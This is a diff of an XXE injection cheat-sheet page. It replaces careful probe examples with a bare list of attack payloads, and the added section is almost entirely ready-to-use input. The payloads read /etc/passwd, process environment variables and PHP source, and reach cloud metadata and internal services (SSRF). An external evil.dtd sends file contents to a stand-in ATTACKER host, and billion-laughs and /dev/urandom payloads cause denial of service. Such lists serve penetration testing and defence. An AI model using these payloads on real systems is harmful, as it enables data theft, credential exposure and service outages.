@@ -37,151 +37,138 @@ XML External Entity injection happens when an XML parser resolves attacker-influ
 
 <details open>
 
-<summary>Internal Entity Expansion</summary>
+<summary>File Retrieval</summary>
 
-Establish that the application parses XML and uses the element where the marker is placed. These controls do not request external resources.
-
-{% code title="Plain XML marker" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<probe><value>XML_MARKER</value></probe>
+{% code title="Read /etc/passwd" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><data>&xxe;</data>
 ```
 {% endcode %}
 
-{% code title="Expand a fixed internal entity" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE probe [<!ENTITY marker "XML_MARKER">]>
-<probe><value>&marker;</value></probe>
+{% code title="Read hostname" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><data>&xxe;</data>
 ```
 {% endcode %}
 
-Expansion proves internal entities are allowed, not that external resolution is enabled.
+{% code title="Read environment variables" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///proc/self/environ">]><data>&xxe;</data>
+```
+{% endcode %}
+
+{% code title="Windows" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><data>&xxe;</data>
+```
+{% endcode %}
+
+{% code title="PHP" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php">]><data>&xxe;</data>
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Local File Resolution</summary>
+<summary>SSRF via XXE</summary>
 
-The root element and insertion point must match the application's XML schema. File content also needs to be compatible with the surrounding XML.
-
-{% code title="Read a Linux hostname through an entity" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE probe [<!ENTITY marker SYSTEM "file:///etc/hostname">]>
-<probe><value>&marker;</value></probe>
+{% code title="AWS metadata via XXE" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><data>&xxe;</data>
 ```
 {% endcode %}
 
-{% code title="Read a Windows text file through an entity" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE probe [<!ENTITY marker SYSTEM "file:///C:/Windows/win.ini">]>
-<probe><value>&marker;</value></probe>
+{% code title="Internal port scan" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://127.0.0.1:8080/">]><data>&xxe;</data>
 ```
 {% endcode %}
 
-{% code title="Transform PHP source before expansion" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE probe [<!ENTITY marker SYSTEM "php://filter/read=convert.base64-encode/resource=index.php">]>
-<probe><value>&marker;</value></probe>
+{% code title="Access internal services" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://internal-host/admin">]><data>&xxe;</data>
 ```
 {% endcode %}
-
-This is PHP-wrapper-specific and depends on the parser's resource loader. Base64 avoids XML metacharacters in the returned bytes.
 
 </details>
 
 <details open>
 
-<summary>Network Resolution & Blind Callbacks</summary>
+<summary>Blind XXE (OOB)</summary>
 
-Use a callback endpoint returning a short XML-compatible marker or an empty external subset. A DNS event alone does not confirm entity content reached the response.
-
-{% code title="Fetch marker text as an external entity" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE probe [<!ENTITY marker SYSTEM "https://callback.example/xxe/marker-01">]>
-<probe><value>&marker;</value></probe>
+{% code title="External DTD for OOB exfil" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % dtd SYSTEM "http://ATTACKER/evil.dtd">%dtd;]><data>&send;</data>
 ```
 {% endcode %}
 
-{% code title="Load a controlled external DTD" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE probe SYSTEM "https://callback.example/xxe/probe-01.dtd">
-<probe><value>XML_MARKER</value></probe>
+{% code title="evil.dtd content for OOB exfil" overflow="wrap" %}
+```text
+<!-- evil.dtd -->
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://ATTACKER/?d=%file;'>">
+%eval;
+%exfil;
 ```
 {% endcode %}
 
-The DTD endpoint can return an empty body; no data extraction is needed to confirm the request.
-
-{% code title="Request an external parameter entity" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE probe [
-  <!ENTITY % remote SYSTEM "https://callback.example/xxe/probe-02.dtd">
-  %remote;
-]>
-<probe><value>XML_MARKER</value></probe>
+{% code title="Blind detection (HTTP callback)" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://ATTACKER/canary">%xxe;]><data>test</data>
 ```
 {% endcode %}
 
-Parameter entity loading may be controlled separately from general external entity loading.
-
-{% code title="Request a known loopback text endpoint" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE probe [<!ENTITY marker SYSTEM "http://127.0.0.1:8080/health">]>
-<probe><value>&marker;</value></probe>
+{% code title="OOB with parameter entity" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % file SYSTEM "file:///etc/hostname"><!ENTITY % dtd SYSTEM "http://ATTACKER/evil.dtd">%dtd;]><data>&send;</data>
 ```
 {% endcode %}
-
-A request can occur even if response content later fails XML parsing.
 
 </details>
 
 <details open>
 
-<summary>Other XML Entry Points</summary>
+<summary>XXE in Different Contexts</summary>
 
-Match the application's supported document type. An image URL in SVG is external resource loading, not automatically an XXE vulnerability.
-
-{% code title="Embed an entity in an SVG text node" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE svg [<!ENTITY marker SYSTEM "file:///etc/hostname">]>
-<svg xmlns="http://www.w3.org/2000/svg" width="300" height="40">
-  <text x="0" y="20">&marker;</text>
-</svg>
+{% code title="XXE via SVG upload" overflow="wrap" %}
+```text
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink"><image xlink:href="file:///etc/hostname"/></svg>
 ```
 {% endcode %}
 
-Depends on the server-side SVG parser; browsers often restrict DTD processing.
+{% code title="XXE via Content-Type change" overflow="wrap" %}
+```text
+Content-Type: text/xml
 
-{% code title="Embed an entity in a SOAP body" overflow="wrap" %}
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE soap:Envelope [<!ENTITY marker SYSTEM "file:///etc/hostname">]>
-<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
-  <soap:Body><probe><value>&marker;</value></probe></soap:Body>
-</soap:Envelope>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><data>&xxe;</data>
 ```
 {% endcode %}
 
-SOAP processors may reject DTDs before the application sees the document.
-
-{% code title="XInclude text-resource check" overflow="wrap" %}
-```xml
-<probe xmlns:xi="http://www.w3.org/2001/XInclude">
-  <value><xi:include href="file:///etc/hostname" parse="text"/></value>
-</probe>
+{% code title="XXE in SOAP request" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><soap:Envelope xmlns:soap="..."><soap:Body><data>&xxe;</data></soap:Body></soap:Envelope>
 ```
 {% endcode %}
-
-This requires a separate XInclude processing step; ordinary XML parsing does not perform it.
 
 </details>
 
+<details open>
+
+<summary>Denial of Service</summary>
+
+{% code title="Billion laughs (XML bomb) — use responsibly" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;"><!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">]><data>&lol3;</data>
+```
+{% endcode %}
+
+{% code title="Read infinite random data" overflow="wrap" %}
+```text
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "/dev/urandom">]><data>&xxe;</data>
+```
+{% endcode %}
+
+</details>
